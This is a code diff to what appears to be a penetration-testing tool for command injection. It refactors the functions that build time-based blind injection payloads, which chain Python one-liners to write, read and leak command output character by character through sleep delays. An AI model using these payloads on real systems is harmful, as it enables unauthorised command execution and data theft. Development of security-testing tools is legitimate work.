@@ -146,18 +146,10 @@ def decision_alter_interpreter(separator, j, TAG, OUTPUT_TEXTFILE, timesec, http
                 settings.RANDOM_VAR_GENERATOR + "1=" + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"with open(\'" + OUTPUT_TEXTFILE + "\') as file: print(len(file.readline()))\"" + settings.CMD_SUB_SUFFIX + separator +
                 settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep($((" + str(timesec) + "*(" + str(j) + "==${" + settings.RANDOM_VAR_GENERATOR + "1}))))\"" + settings.CMD_SUB_SUFFIX
                 )
-    elif separator in ("&", "&&") and checks.substitution_nests():
-      payload = separator + tb_payloads._py_timed_comparison(timesec, j,
+    elif separator in ("&", "&&", "|", "||") and checks.substitution_nests():
+      payload = tb_payloads._timed_lead(separator) + tb_payloads._py_timed_comparison(timesec, j,
                   settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"f = open('" + OUTPUT_TEXTFILE + "', 'w')\nf.write('" + TAG + "')\nf.close()\n\"" + settings.CMD_SUB_SUFFIX +
                   settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"with open('" + OUTPUT_TEXTFILE + "') as file: print(len(file.readline()))\"" + settings.CMD_SUB_SUFFIX)
-    elif separator in ("|", "||") and checks.substitution_nests():
-      pipe = "|"
-      payload = (pipe +
-                settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"f = open('" + OUTPUT_TEXTFILE + "', 'w')\nf.write('" + TAG + "')\nf.close()\n\"" + settings.CMD_SUB_SUFFIX + settings.SINGLE_WHITESPACE +
-                # Find the length of the output, using readline().
-                "[ " + str(j) + " -ne " + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"with open(\'" + OUTPUT_TEXTFILE + "\') as file: print(len(file.readline()))\") ] " + "||" +
-                settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep(0)\"" + settings.CMD_SUB_SUFFIX + pipe + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep(" + str(timesec) + ")\") "
-                )
     else:
       pass
 
@@ -285,17 +277,10 @@ def cmd_execution_alter_interpreter(separator, cmd, j, OUTPUT_TEXTFILE, timesec,
                 settings.RANDOM_VAR_GENERATOR + "1=" + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"with open(\'" + OUTPUT_TEXTFILE + "\') as file: print(len(file.readline()))\"" + settings.CMD_SUB_SUFFIX + separator +
                 settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\ntime.sleep($((" + str(timesec) + "*(" + str(j) + "==${" + settings.RANDOM_VAR_GENERATOR + "1}))))\"" + settings.CMD_SUB_SUFFIX
                 )
-    elif separator in ("&", "&&") and checks.substitution_nests():
-      payload = separator + tb_payloads._py_timed_comparison(timesec, j,
+    elif separator in ("&", "&&", "|", "||") and checks.substitution_nests():
+      payload = tb_payloads._timed_lead(separator) + tb_payloads._py_timed_comparison(timesec, j,
                   tb_payloads._py_write_expr(cmd, OUTPUT_TEXTFILE) +
                   settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"with open('" + OUTPUT_TEXTFILE + "') as file: print(len(file.readline()))\"" + settings.CMD_SUB_SUFFIX)
-    elif separator in ("|", "||") and checks.substitution_nests():
-      pipe = "|"
-      payload = (pipe +
-                tb_payloads._py_write_expr(cmd, OUTPUT_TEXTFILE) + settings.SINGLE_WHITESPACE +
-                "[ " + str(j) + " -ne " + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"with open(\'" + OUTPUT_TEXTFILE + "\') as file: print(len(file.readline()))\") ] " + "||" +
-                settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\ntime.sleep(0)\"" + settings.CMD_SUB_SUFFIX + pipe + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\ntime.sleep(" + str(timesec) + settings.CMD_SUB_SUFFIX + "\"" + settings.CMD_SUB_SUFFIX
-                )
     else:
       pass
 
@@ -377,7 +362,6 @@ __Warning__: The alternative shells are still experimental.
 def get_char_alter_interpreter(separator, OUTPUT_TEXTFILE, num_of_chars, ascii_char, timesec, http_request_method, operator="-le"):
   payload = ""
   win_operator = "GEQ" if operator == "-le" else "EQU"
-  inverted_operator = "-gt" if operator == "-le" else "-ne"
   arith_operator = "<=" if operator == "-le" else "=="
   if settings.TARGET_OS == settings.OS.WINDOWS:
     chain = checks.windows_separator(separator)
@@ -391,15 +375,9 @@ def get_char_alter_interpreter(separator, OUTPUT_TEXTFILE, num_of_chars, ascii_c
                 settings.RANDOM_VAR_GENERATOR + "=" + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"with open('" + OUTPUT_TEXTFILE +"') as file: print(ord(file.readlines()[0][" + str(num_of_chars - 1) + "]))\nexit(0)\"" + settings.CMD_SUB_SUFFIX + separator +
                 settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep($((" + str(timesec) + "*(" + str(ascii_char) + arith_operator + "${" + settings.RANDOM_VAR_GENERATOR + "}))))\"" + settings.CMD_SUB_SUFFIX
                 )
-    elif separator in ("&", "&&") and checks.substitution_nests():
-      payload = separator + tb_payloads._py_timed_comparison(timesec, ascii_char,
-                  settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"with open('" + OUTPUT_TEXTFILE + "') as file: print(file.readlines()[0][" + str(num_of_chars - 1) + "])\"" + settings.CMD_SUB_SUFFIX, arith_operator)
-    elif separator in ("|", "||") and checks.substitution_nests():
-      pipe = "|"
-      payload = (pipe +
-                "[ " + str(ascii_char) + settings.SINGLE_WHITESPACE + inverted_operator + settings.SINGLE_WHITESPACE + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"with open('" + OUTPUT_TEXTFILE +"') as file: print(ord(file.readlines()[0][" + str(num_of_chars - 1) + "]))\nexit(0)\") ] " + "||" +
-                settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep(0)\"" + settings.CMD_SUB_SUFFIX + pipe + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep(" + str(timesec) + settings.CMD_SUB_SUFFIX + "\"" + settings.CMD_SUB_SUFFIX
-                )
+    elif separator in ("&", "&&", "|", "||") and checks.substitution_nests():
+      payload = tb_payloads._timed_lead(separator) + tb_payloads._py_timed_comparison(timesec, ascii_char,
+                  settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"with open('" + OUTPUT_TEXTFILE + "') as file: print(ord(file.readlines()[0][" + str(num_of_chars - 1) + "]))\"" + settings.CMD_SUB_SUFFIX, arith_operator)
     else:
       pass
 
@@ -423,15 +401,9 @@ def fp_result_alter_interpreter(separator, OUTPUT_TEXTFILE, num_of_chars, ascii_
                 settings.RANDOM_VAR_GENERATOR + "=" + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"with open('" + OUTPUT_TEXTFILE +"') as file: print(file.readlines()[0][" + str(num_of_chars - 1) + "])\nexit(0)\"" + settings.CMD_SUB_SUFFIX + separator +
                 settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep($((" + str(timesec) + "*(" + str(ascii_char) + "==${" + settings.RANDOM_VAR_GENERATOR + "}))))\"" + settings.CMD_SUB_SUFFIX
                 )
-    elif separator in ("&", "&&") and checks.substitution_nests():
-      payload = separator + tb_payloads._py_timed_comparison(timesec, ascii_char,
+    elif separator in ("&", "&&", "|", "||") and checks.substitution_nests():
+      payload = tb_payloads._timed_lead(separator) + tb_payloads._py_timed_comparison(timesec, ascii_char,
                   settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"with open('" + OUTPUT_TEXTFILE + "') as file: print(file.readlines()[0][" + str(num_of_chars - 1) + "])\nexit(0)\"" + settings.CMD_SUB_SUFFIX)
-    elif separator in ("|", "||") and checks.substitution_nests():
-      pipe = "|"
-      payload = (pipe +
-                "[ " + str(ascii_char) + " -ne  " + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"with open('" + OUTPUT_TEXTFILE +"') as file: print(file.readlines()[0][" + str(num_of_chars - 1) + "])\nexit(0)\") ] " + "||" +
-                settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep(0)\"" + settings.CMD_SUB_SUFFIX + pipe + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep(" + str(timesec) + settings.CMD_SUB_SUFFIX + "\"" + settings.CMD_SUB_SUFFIX
-                )
     else:
       pass
 
@@ -538,8 +510,10 @@ def oracle_get_char(separator, OUTPUT_TEXTFILE, num_of_chars, ascii_char, operat
   # the file used to be joined into a single line before any of this was read. Taken by awk as an
   # argument instead, the way the delay-based technique already takes its own bytes, a newline is
   # a position like any other.
+  # Held inside the reading's own substitution, so written as one that nests where backticks are in use.
+  inner_prefix, inner_suffix = settings.NESTING_SUBSTITUTION if checks.using_backticks() else (settings.CMD_SUB_PREFIX, settings.CMD_SUB_SUFFIX)
   ordinal = checks.byte_ordinal(tb_payloads._ordinal_arg_byte(
-              settings.CMD_SUB_PREFIX + file_text(OUTPUT_TEXTFILE) + settings.CMD_SUB_SUFFIX,
+              inner_prefix + file_text(OUTPUT_TEXTFILE) + inner_suffix,
               num_of_chars))
   payload = separator + bb_payloads._decide(separator, str(ascii_char) + settings.SINGLE_WHITESPACE + operator + settings.SINGLE_WHITESPACE + ordinal)
   return checks.terminate_payload(payload, separator)
